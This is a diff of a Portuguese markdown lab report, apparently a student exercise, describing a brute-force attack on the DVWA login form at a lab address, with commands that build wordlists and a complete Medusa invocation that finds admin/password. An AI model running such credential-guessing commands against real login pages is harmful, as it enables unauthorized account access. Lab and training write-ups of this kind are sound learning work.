@@ -81,39 +81,50 @@ Para confirmar o acesso, realizei a autenticação diretamente no servidor FTP d
 
 Acesso concedido à máquina alvo com sucesso.
 
+---
 
-# Simulando um Ataque de Brute Force de Senhas em Formulario Web
+## Cenário 2: Ataque de Brute Force em Formulário Web (DVWA)
 
 ### 1. Reconhecimento
 
-Primeiramente verificaremos como o comportamento do alvo, ao acessar o formulario foi verificado que, quando são inseridas credenciais não validas, a pagina manda um retorno de "Login failed", essa informação será bastante util para a penetração.
+Primeiramente, analisamos o comportamento da página de login do **DVWA**. Ao inserir credenciais inválidas, a aplicação retorna a mensagem `"Login failed"`. Essa resposta é fundamental para configurar o critério de falha no ataque automatizado.
 
-![alt text](images/DVWA.png)
+![Tela de login do DVWA exibindo a mensagem Login failed após tentativa inválida](images/DVWA.png)
 
 ### 2. Preparação
 
-Para a quebra de senhas, utilizaremos duas wordlists criadas no proprio terminal da maquina atacante, com as credenciais mais utilizadas na internet.
+Para o ataque ao formulário web, utilizei duas *wordlists* geradas diretamente no terminal da máquina atacante (`usuario.txt` e `senha.txt`):
 
-Lista de Usuarios: usuario.txt
-Lista de Senhas: senha.txt
+- **Lista de Usuários:** `usuario.txt`
+- **Lista de Senhas:** `senha.txt`
 
-![alt text](images/Wordlists.png)
+```bash
+echo -e "usuario\nadm\nmsf\nadmin\nhost\nmsfadmin\nuser" > usuario.txt
+echo -e "msfadmin\npass\npassword\nsenha123\npassword321\npass123\n123" > senha.txt
+```
 
-'''bash
-echo -e "usuario\nadm\nmsf\nadmin\nhost\nnmsfadmin\nuser" > usuario.txt
-echo -e "nmsfadimin\npass\npassword\nsenha123\npassword321\npass123\n123" > senha.txt
-'''
+![Criação e exibição do conteúdo dos arquivos usuario.txt e senha.txt no terminal](images/Wordlists.png)
 
 ### 3. Ataque
 
+Executei o Medusa utilizando o módulo `http` e informando o caminho da página, o formato dos campos do formulário e o critério de falha (`FAIL=Login failed`):
 
-
-![alt text](images/Teste_credenciais_formulario-web.png)
-
-'''bash
+```bash
 medusa -h 10.0.2.3 -U usuario.txt -P senha.txt -M http \
--m PAGE:'/dvwa/login.php' \
--m FORM:'username=^USER^&password=^PASS^&Login=Login' \
--m 'FAIL=Login failed' -t 6
-'''
+  -m PAGE:'/dvwa/login.php' \
+  -m FORM:'username=^USER^&password=^PASS^&Login=Login' \
+  -m 'FAIL=Login failed' -t 6
+```
+
+- `-m PAGE`: caminho da página de autenticação
+- `-m FORM`: payload POST com os marcadores `^USER^` e `^PASS^`
+- `-m FAIL`: texto esperado na resposta quando o login falha
+
+![Saída do Medusa no módulo HTTP indicando múltiplas combinações como SUCCESS](images/Teste_credenciais_formulario-web.png)
+
+Neste cenário, a credencial válida confirmada para o DVWA foi **`admin`** / **`password`**. Para comprovar, realizei o login diretamente no formulário web:
+
+![Acesso autenticado com sucesso no painel do DVWA usando admin e password](images/DVWA-Log-Sucessfull.png)
+
+---
 
